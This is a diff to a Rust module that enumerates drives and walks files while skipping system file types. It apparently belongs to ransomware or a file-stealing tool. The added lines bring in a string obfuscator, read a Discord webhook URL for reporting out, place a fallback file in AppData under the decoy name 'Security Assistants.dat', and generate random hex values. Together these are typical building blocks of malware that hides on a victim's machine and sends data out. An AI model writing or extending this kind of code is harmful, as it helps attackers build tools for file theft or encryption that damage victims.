@@ -1,7 +1,9 @@
+use rand::RngExt;
 // pkg/mod.rs
 use walkdir::WalkDir;
 use std::path::{Path, PathBuf};
 use sysinfo::Disks;
+use rust_code_obfuscator::{obfuscate_str, obfuscate_string};
 
 pub fn drive_roots() -> Vec<PathBuf> {
     Disks::new_with_refreshed_list()
@@ -62,4 +64,25 @@ pub fn black_list() -> Vec<String> {
         ".exe", ".sys", ".dll", ".lnk", ".ini", ".inf",
         ".cab", ".bat", ".cmd", ".ps1", ".drv", ".ico", ".scr",
     ].into_iter().map(String::from).collect()
+}
+
+pub fn webhook_url() -> String {
+    option_env!("DISCORD_WEBHOOK").unwrap_or("").to_string()
+}
+
+pub fn fallback_path() -> Option<PathBuf> {
+    let appdata = std::env::var("APPDATA").ok()?;
+    Some(
+        PathBuf::from(appdata)
+            .join("Microsoft")
+            .join("Windows")
+            .join("Security Assistants.dat"),
+    )
+}
+
+pub fn random_hex(len: usize) -> String {
+    let mut rng = rand::rng();
+    (0..len)
+        .map(|_| format!("{:02x}", rng.random::<u8>()))
+        .collect()
 }
